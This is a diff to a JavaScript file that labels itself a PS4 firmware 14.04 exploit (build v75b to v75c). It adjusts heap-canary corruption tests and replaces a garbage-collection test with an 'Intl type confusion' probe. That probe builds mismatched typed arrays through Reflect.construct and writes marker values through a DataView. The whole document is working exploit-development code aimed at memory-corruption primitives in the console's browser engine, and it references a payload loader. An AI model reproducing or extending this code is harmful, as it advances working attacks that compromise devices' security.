@@ -487,14 +487,14 @@ var arw = {
     (function() {
       try {
         var canaries = [];
-        for (var i = 0; i < 10; i++) {
+        for (var i = 0; i < 2; i++) {
           var c = new Uint8Array(64);
           for (var j = 0; j < 64; j++) c[j] = 0xAB;
           canaries.push(c);
         }
         var rc = Reflect.construct(Uint8Array, [100], Float64Array);
         for (var i = 0; i < 100; i++) rc[i] = 0;
-        for (var i = 0; i < 10; i++) {
+        for (var i = 0; i < 2; i++) {
           var c = new Uint8Array(64);
           for (var j = 0; j < 64; j++) c[j] = 0xCD;
           canaries.push(c);
@@ -511,7 +511,7 @@ var arw = {
             if (canaries[i][j] !== 0xAB && canaries[i][j] !== 0xCD) { corrupted++; break; }
           }
         }
-        logger.info('canary corrupted: ' + corrupted + '/20');
+        logger.info('canary corrupted: ' + corrupted + '/4');
       } catch(e) { logger.info('test2 err: ' + e.message.substring(0,80)); }
     })();
 
@@ -633,22 +633,27 @@ var arw = {
       } catch(e) { logger.info('test8 err: ' + e.message.substring(0,80)); }
     })();
 
-    // === Test 9: GC pressure + WeakRef ===
-    logger.info('=== Test 9: GC pressure ===');
+    // === Test 9: Intl type confusion ===
+    logger.info('=== Test 9: Intl probe ===');
     (function() {
       try {
-        var collected = false;
-        var ref;
-        (function() {
-          var obj = { marker: 'alive' };
-          ref = new WeakRef(obj);
-          new FinalizationRegistry(function() { collected = true; }).register(obj);
-        })();
-        for (var i = 0; i < 5000; i++) {
-          var x = new ArrayBuffer(1024);
-        }
-        var alive = ref.deref();
-        logger.info('after 5MB alloc: alive=' + (alive !== undefined) + ' collected=' + collected);
+        var rc = Reflect.construct(Uint8Array, [100], Int32Array);
+        for (var i = 0; i < 100; i++) rc[i] = i;
+        try {
+          var collator = new Intl.Collator();
+          logger.info('Intl.Collator: OK');
+        } catch(e) { logger.info('Intl err: ' + e.message.substring(0,60)); }
+        try {
+          var nf = new Intl.NumberFormat();
+          logger.info('Intl.NumberFormat: OK');
+        } catch(e) { logger.info('NF err: ' + e.message.substring(0,60)); }
+        try {
+          var rc2 = Reflect.construct(Uint8Array, [100], Uint32Array);
+          for (var i = 0; i < 100; i++) rc2[i] = i;
+          var dv = new DataView(rc2.buffer);
+          dv.setUint32(0, 0x41414141, true);
+          logger.info('DV on RC2 buf: [0]=0x' + rc2[0].toString(16) + ' [3]=0x' + rc2[3].toString(16));
+        } catch(e) { logger.info('DV RC2 err: ' + e.message.substring(0,60)); }
       } catch(e) { logger.info('test9 err: ' + e.message.substring(0,80)); }
     })();
 
@@ -1700,7 +1705,7 @@ async function load_payload() {
 // ============================================================
 async function main() {
   logger.init();
-  logger.info('=== PS4 14.04 Exploit (wobkot-based) BUILD:v75b ===');
+  logger.info('=== PS4 14.04 Exploit (wobkot-based) BUILD:v75c ===');
 
   try {
     version.init();
